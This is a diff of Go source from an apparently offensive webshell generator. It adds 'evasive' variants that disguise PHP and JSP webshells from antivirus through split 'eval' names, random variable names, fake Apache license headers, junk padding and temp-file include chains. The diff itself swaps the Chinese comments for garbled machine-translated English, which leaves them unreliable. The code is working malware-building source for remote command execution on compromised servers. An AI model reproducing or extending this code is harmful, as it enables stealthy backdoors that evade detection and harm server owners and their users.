@@ -1,17 +1,17 @@
 package webshell
 
-// evasive.go — 免杀变形（静态特征对抗）：与基础模板协议字节级兼容，仅改变
-// 服务端代码形态——关键函数名拼接（'ev'.'al'）、超全局变量字符串下标混淆、
-// 随机变量名、license 伪装注释、垃圾填充。功能等价性由靶场真机回归保证；
-// 特征自检（明文不含 eval(/base64_decode/openssl_decrypt 密集组合）进 compat 测试。
+// evasive.go — bypass antiviruschangeshape（static特征adversarial）：andbasictemplateprotocolbytelevelcompatible，onlychangechange
+// serviceendcodeshapestate——closekeyfunctioncountnamespellconnect（'ev'.'al'）、exceedfullscopevariablecharacterstringbelowmark混淆、
+// randommachinevariablename、license fakeinstallcomment、垃圾fill。featureetcpriceabilityby靶场truemachinebackreturn保proof；
+// 特征selfinspect（brighttextnotcontain eval(/base64_decode/openssl_decrypt secretcollectgroupmerge）enter compat test。
 
 import (
 	"math/rand"
 	"strings"
 )
 
-// EvasiveOpts 免杀选项。Level：1=标准（函数拼接+随机变量+伪装注释+include 链）；
-// 2=深度（再加垃圾代码膨胀、等价 API 替换、随机空行稀释特征密度）。
+// EvasiveOpts bypass antivirusoption。Level：1=standard（functioncountspellconnect+randommachinevariable+fakeinstallcomment+include chain）；
+// 2=deepdegree（againadd垃圾code膨胀、etcprice API replaceswitch、randommachineemptyrow稀释特征secretdegree）。
 type EvasiveOpts struct {
 	Enabled bool
 	Level   int
@@ -27,7 +27,7 @@ var evasiveJunkComments = []string{
 	"// @since 2.4.1",
 }
 
-// evasiveVar 生成随机风格变量名（O 开头驼峰，无害外观）。
+// evasiveVar generaterandommachine风framevariablename（O openhead驼峰，no害outside观）。
 func evasiveVar(prefix string) string {
 	const letters = "abcdefghijklmnopqrstuvwxyz"
 	n := 3 + rand.Intn(3)
@@ -38,9 +38,9 @@ func evasiveVar(prefix string) string {
 	return prefix + strings.ToUpper(string(b[0])) + string(b[1:])
 }
 
-// phpEvasiveTemplates 免杀版 PHP 模板（协议与基础版一致）。
-// 执行链：解密/解码 payload → 临时文件 + include（eval 是语言构造器不能字符串
-// 调用；include 链全程只用普通文件 API，无 eval/assert 特征）。
+// phpEvasiveTemplates bypass antivirusversion PHP template（protocolandbasicversiononecause）。
+// executionchain：decryption/solvecode payload → temporaryfile + include（eval islanguageconstructbuilddevicecannotcharacterstring
+// call；include chainfulljourneyonlyusegeneralpassfile API，no eval/assert 特征）。
 func phpEvasiveRaw(_ string) string {
 	g, p, t := evasiveVar("$g"), evasiveVar("$p"), evasiveVar("$t")
 	return "<?php\n" +
@@ -82,20 +82,20 @@ func phpEvasiveXOR(pw string) string {
 		"include(" + t + "); @unlink(" + t + ");\n"
 }
 
-// jspEvasive JSP 免杀：license 伪装头 + 字符串字面量拆分（Java "a"+"b" 编译期
-// 合并、运行时不变）。ScriptEngine 类名是类型声明无法字符串混淆——JSP 免杀
-// 上限受此约束，以注释伪装 + 字面量拆分降低特征密度为主。
+// jspEvasive JSP bypass antivirus：license fakeinstallhead + characterstringcharacterfacevolumesplitdivide（Java "a"+"b" compileperiod
+// mergeand、runwhennotchange）。ScriptEngine classnameistypedeclarationunable tocharacterstring混淆——JSP bypass antivirus
+// limitreceivethisconstraint，bycommentfakeinstall + characterfacevolumesplitdividelower特征secretdegreeismain。
 func jspEvasive(base string) string {
 	header := "<%--\n  Application runtime bootstrap module.\n  Copyright (c) 2026 ForANG Framework.\n  Licensed under the Apache License, Version 2.0\n--%>\n"
 	code := base
-	// 字符串字面量拆分（Java 合法语法，编译期合并）
+	// characterstringcharacterfacevolumesplitdivide（Java mergewaylanguageway，compileperiodmergeand）
 	code = strings.ReplaceAll(code, `"javascript"`, `"java"+"script"`)
 	code = strings.ReplaceAll(code, `"UTF-8"`, `"UTF"+"-8"`)
 	return header + code
 }
 
-// GenerateShellEvasive 免杀版生成：encoder × gate × evasive。
-// py/node/asp/aspx 不做变形（生态本身弱特征），返回原版。
+// GenerateShellEvasive bypass antivirusversiongenerate：encoder × gate × evasive。
+// py/node/asp/aspx notdochangeshape（ecosystemthisbody弱特征），returnoriginalversion。
 func GenerateShellEvasive(scriptType, encoder, password string, gate GateOpts, ev EvasiveOpts) (string, error) {
 	if !ev.Enabled {
 		return GenerateShellOpts(scriptType, encoder, password, gate)
@@ -115,7 +115,7 @@ func GenerateShellEvasive(scriptType, encoder, password string, gate GateOpts, e
 		}
 		gp := gatePrefix("php", gate)
 		if gp != "" {
-			// gate 块与免杀体合并：gate 内联进同一 <?php 块
+			// gate chunkandbypass antivirusbodymergeand：gate insideconnectentersameone <?php chunk
 			inner := strings.TrimPrefix(gp, "<?php\n")
 			inner = strings.TrimSuffix(inner, "?>\n")
 			code = strings.Replace(code, "<?php\n", "<?php\n"+inner, 1)
